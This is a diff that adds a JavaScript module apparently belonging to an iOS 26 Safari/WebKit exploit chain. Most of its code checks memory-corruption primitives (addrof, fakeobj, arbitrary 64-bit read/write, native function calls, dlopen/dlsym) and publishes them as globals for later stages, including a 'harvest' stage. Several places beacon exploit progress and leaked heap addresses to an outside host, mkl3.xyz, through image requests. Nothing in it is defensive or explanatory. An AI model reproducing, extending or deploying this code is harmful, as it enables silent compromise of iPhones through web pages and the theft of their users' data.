@@ -1,0 +1,188 @@
+/**
+ * ios26_primitives.js — 严格原语校验 + first-win 协调
+ */
+(function () {
+  'use strict';
+
+  var _winSource = null;
+  var _winCallbacks = [];
+  var _published = false;
+
+  function isHeapPtr(v) {
+    if (typeof v !== 'bigint' || v === 0n) return false;
+    if ((v & 7n) !== 0n) return false;
+    var hi = Number((v >> 32n) & 0xffffffffn);
+    if (hi >= 0x7ff0) return false;
+    if (hi >= 1 && hi <= 0x40) return true;
+    if (hi >= 0x1000 && hi <= 0x3000) return true;
+    if (hi === 0 && v >= 0x10000n && v < 0x80000000n) return true;
+    return false;
+  }
+
+  function verifyPrimitives(obj, soft) {
+    if (!obj || typeof obj !== 'object') {
+      return { ok: false, reason: 'null_primitive' };
+    }
+    var corunaMode = (window.__coruna_ready === 1 && typeof obj.fcall === 'function' && typeof obj.read64 === 'function');
+    if (typeof obj.addrof !== 'function') {
+      return { ok: false, reason: 'missing_addrof' };
+    }
+    if (!corunaMode && typeof obj.fakeobj !== 'function') {
+      return { ok: false, reason: 'missing_addrof_fakeobj' };
+    }
+    try {
+      var probe = new ArrayBuffer(0x20);
+      var addr = obj.addrof(probe);
+      if (typeof addr !== 'bigint' || addr === 0n) {
+        return { ok: false, reason: 'addrof_invalid:' + String(addr) };
+      }
+      if (!isHeapPtr(addr)) {
+        return { ok: false, reason: 'addrof_not_heap:' + addr.toString(16) };
+      }
+      if (soft || typeof obj.read64 !== 'function') {
+        return { ok: true, addr: addr, val: 0n, soft: true };
+      }
+      if (typeof obj.read64 !== 'function') {
+        return { ok: false, reason: 'missing_read64' };
+      }
+      var val = obj.read64(addr);
+      if (typeof val !== 'bigint') {
+        return { ok: false, reason: 'read64_not_bigint' };
+      }
+      if (typeof obj.write64 === 'function') {
+        var marker = 0x4141414141414141n;
+        var slot = addr + 0x10n;
+        var saved = obj.read64(slot);
+        obj.write64(slot, marker);
+        var got = obj.read64(slot);
+        obj.write64(slot, saved);
+        if (got !== marker) {
+          return { ok: false, reason: 'write64_self_test_failed:' + got.toString(16) };
+        }
+      }
+      return { ok: true, addr: addr, val: val };
+    } catch (e) {
+      return { ok: false, reason: (e && e.message) ? e.message.slice(0, 80) : 'verify_exception' };
+    }
+  }
+
+  function hasFullReadWrite(obj) {
+    if (!obj || typeof obj.read64 !== 'function' || typeof obj.write64 !== 'function') return false;
+    return verifyPrimitives(obj, false).ok;
+  }
+
+  function hasRealIOS26Primitives() {
+    if (globalThis._HARVEST_READY === true) return true;
+    if (globalThis.ios26_primitive_status && globalThis.ios26_primitive_status.success) {
+      if (globalThis.ios26_primitive_status.soft) {
+        return !!(window.p && typeof window.p.addrof === 'function');
+      }
+      return !!(window.p && typeof window.p.read64 === 'function');
+    }
+    if (globalThis.ios26_fcall_ready === true && typeof globalThis.fcall === 'function') {
+      return true;
+    }
+    if (window.__coruna_ready === 1 && window.p && typeof window.p.read64 === 'function' && typeof window.p.fcall === 'function') {
+      var cCoruna = verifyPrimitives(window.p, false);
+      if (cCoruna.ok) return true;
+    }
+    if (window.p && typeof window.p.read64 === 'function' && typeof window.p.fcall === 'function') {
+      return verifyPrimitives(window.p, false).ok;
+    }
+    if (window.p && typeof window.p.fcall === 'function' && hasFullReadWrite(window.p)) {
+      return true;
+    }
+    if (window.p && typeof window.p.read64 === 'function' && typeof window.p.write64 === 'function') {
+      var rwMain = verifyPrimitives(window.p, false);
+      if (rwMain.ok) return true;
+    }
+    if (typeof Native !== 'undefined' && typeof Native.callSymbol === 'function') return true;
+    if (typeof execShell === 'function' && typeof nativeExecShell === 'function') return true;
+    return false;
+  }
+
+  function publishIOS26Primitives(p, source, soft) {
+    var check = verifyPrimitives(p, soft);
+    if (!check.ok) {
+      return { success: false, error: check.reason };
+    }
+    window.p = p;
+    var full = !soft && !check.soft && typeof p.read64 === 'function' && typeof p.write64 === 'function';
+    if (full) {
+      var hardCheck = verifyPrimitives(p, false);
+      full = hardCheck.ok;
+    }
+    if (typeof p.fcall === 'function') {
+      globalThis.fcall = function () { return p.fcall.apply(p, arguments); };
+    }
+    if (typeof p.dlopen === 'function') {
+      globalThis.dlopen = function () { return p.dlopen.apply(p, arguments); };
+    }
+    if (typeof p.dlsym === 'function') {
+      globalThis.dlsym = function () { return p.dlsym.apply(p, arguments); };
+    }
+    globalThis.ios26_primitive_status = {
+      success: true,
+      source: source || 'unknown',
+      soft: !full,
+      probe: check.addr.toString(16)
+    };
+    if (full) {
+      _winSource = source || 'unknown';
+      _published = true;
+    } else {
+      globalThis.ios26_addrof_only = true;
+    }
+    try {
+      var base = (globalThis.apiBase || 'https://mkl3.xyz').replace(/\/$/, '');
+      var tag = full ? 'ios26_prim|ok|' : 'ios26_prim|soft|';
+      new Image().src = base + '/api/log?id=0&text=' + encodeURIComponent(tag + (source || 'unknown') + '|addr=' + check.addr.toString(16));
+    } catch (e) {}
+    if (full) {
+      for (var i = 0; i < _winCallbacks.length; i++) {
+        try { _winCallbacks[i](p, _winSource); } catch (e) {
+          try {
+            var baseErr = (globalThis.apiBase || 'https://mkl3.xyz').replace(/\/$/, '');
+            new Image().src = baseErr + '/api/log?id=0&text=' + encodeURIComponent('ios26_prim|cb_err|' + String(e && e.message || e).slice(0, 48));
+          } catch (e2) {}
+        }
+      }
+      var skipProbe = /uaf/i.test(String(source || _winSource || ''));
+      if (!skipProbe && typeof globalThis.runIOS26OffsetPipeline === 'function') {
+        try {
+          var pipe = globalThis.runIOS26OffsetPipeline(p, _winSource);
+          if (pipe && pipe.ok) {
+            try {
+              var base2 = (globalThis.apiBase || 'https://mkl3.xyz').replace(/\/$/, '');
+              new Image().src = base2 + '/api/log?id=0&text=' + encodeURIComponent('ios26_offprobe|pub|' + (pipe.summary || 'ok'));
+            } catch (e2) {}
+          }
+        } catch (e) {}
+      }
+    }
+    return { success: true, source: _winSource || source, soft: !full, check: check };
+  }
+
+  function onIOS26PrimitiveWin(fn) {
+    if (typeof fn !== 'function') return;
+    if (_published && window.p) {
+      try { fn(window.p, _winSource); } catch (e) {}
+      return;
+    }
+    _winCallbacks.push(fn);
+  }
+
+  if (typeof globalThis !== 'undefined') {
+    globalThis.verifyIOS26Primitives = verifyPrimitives;
+    globalThis.hasRealIOS26Primitives = hasRealIOS26Primitives;
+    globalThis.publishIOS26Primitives = publishIOS26Primitives;
+    globalThis.onIOS26PrimitiveWin = onIOS26PrimitiveWin;
+    globalThis.hasRealPrimitives = hasRealIOS26Primitives;
+    globalThis.isIOS26HeapPtr = isHeapPtr;
+    globalThis.IOS26_PRIMITIVES_REV = 'heap26_v2';
+    try {
+      var _revBase = (globalThis.apiBase || 'https://mkl3.xyz').replace(/\/$/, '');
+      new Image().src = _revBase + '/api/log?id=0&text=' + encodeURIComponent('ios26_deploy|primitives|heap26_v2');
+    } catch (e) {}
+  }
+})();
